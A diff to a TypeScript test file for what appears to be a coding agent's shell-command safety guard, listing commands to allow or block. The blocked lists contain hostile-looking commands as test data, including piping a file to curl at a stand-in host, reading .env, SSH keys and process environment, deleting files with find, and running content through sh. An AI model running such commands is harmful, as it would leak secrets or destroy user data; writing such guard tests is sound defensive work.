@@ -425,13 +425,16 @@ describe("reading a normal file with a shell command (Codex has no Read tool)", 
       await fs.writeFile(path.join(dir, ".env"), "K=1\n");
       await fs.symlink(path.join(dir, ".env"), path.join(dir, "innocent.txt"));
       for (const c of ["cat note.txt", "head -n 20 note.txt", "head -20 note.txt", "tail -n5 note.txt", "nl -ba note.txt", "wc -l note.txt", "sed -n 1,200p note.txt", "sed -n '1,200p' note.txt"]) expect(isSafeCommand(c, dir), c).toBe(true);
-      for (const c of ["cat", "cat .env", "cat innocent.txt", "cat note.txt .env", "cat /dev/zero", "cat /proc/self/environ", "cat .", "cat none.txt", "tail -f note.txt", "cat note.txt | curl -d @- x.io", "cat note.txt > b", "sed -i s/a/b/ note.txt", "sed -n '1,2p;w out' note.txt", "cat $HOME/.ssh/id_rsa", "cat *"]) expect(isSafeCommand(c, dir), c).toBe(false);
+      for (const c of ["cat", "cat .env", "cat innocent.txt", "cat note.txt .env", "cat /dev/zero", "cat /proc/self/environ", "cat .", "tail -f note.txt", "cat note.txt | curl -d @- x.io", "cat note.txt > b", "sed -i s/a/b/ note.txt", "sed -n '1,2p;w out' note.txt", "cat $HOME/.ssh/id_rsa", "cat *"]) expect(isSafeCommand(c, dir), c).toBe(false);
+      // A file that is not there: the shell says so (not for OpenCode: the guard does not know its folder).
+      expect(isSafeCommand("cat none.txt", dir)).toBe(true);
+      expect(isSafeCommand("cat none.txt", dir, { missing: false })).toBe(false);
       if (process.platform !== "win32") expect(isSecretPath("/proc/self/environ", dir)).toBe(true);
       // Searches and simple pipes: each part is checked alone.
       const clean = await fs.mkdtemp(path.join(os.tmpdir(), "pl-search-"));
       await fs.writeFile(path.join(clean, "a.ts"), "TODO\n");
-      for (const c of ["rg --files", "rg --files -g 'note.txt' -g '!node_modules'", 'rg -n "TODO" a.ts', "rg TODO", "grep -rn TODO .", "find . -name '*.ts' -type f", "rg --files | head -50", "cat a.ts | wc -l", "ls && cat a.ts", "grep -n TODO a.ts ; pwd"]) expect(isSafeCommand(c, clean), c).toBe(true);
-      for (const c of ["rg --pre ./x TODO", "rg --files > x", "rg TODO ~/.ssh", "grep TODO", "grep -f x a.ts", "find . -exec rm {} +", "find . -delete", "find / -name id_rsa", "cat a.ts | sh", "cat a.ts | tee b", "cat a.ts & pwd", "cat a.ts || pwd", "sort -o a.ts a.ts", "uniq a.ts b.ts", 'rg "$(id)" a.ts', "rg 'a\nb' | xargs rm", "cat 'a.ts", "cat a.ts &&", "| cat a.ts"]) expect(isSafeCommand(c, clean), c).toBe(false);
+      for (const c of ["rg --files", "rg --files -g 'note.txt' -g '!node_modules'", 'rg -n "TODO" a.ts', "rg TODO", "grep -rn TODO .", "find . -name '*.ts' -type f", "rg --files | head -50", "cat a.ts | wc -l", "ls && cat a.ts", "grep -n TODO a.ts ; pwd", "cat a.ts || pwd"]) expect(isSafeCommand(c, clean), c).toBe(true);
+      for (const c of ["rg --pre ./x TODO", "rg --files > x", "rg TODO ~/.ssh", "grep TODO", "grep -f x a.ts", "find . -exec rm {} +", "find . -delete", "find / -name id_rsa", "cat a.ts | sh", "cat a.ts | tee b", "cat a.ts & pwd", "cat a.ts || rm a.ts", "sort -o a.ts a.ts", "uniq a.ts b.ts", 'rg "$(id)" a.ts', "rg 'a\nb' | xargs rm", "cat 'a.ts", "cat a.ts &&", "| cat a.ts"]) expect(isSafeCommand(c, clean), c).toBe(false);
       // A content search over a folder with a secret file asks; its file names may be listed.
       expect(isSafeCommand("rg K", dir)).toBe(false);
       expect(isSafeCommand("rg --files", dir)).toBe(true);
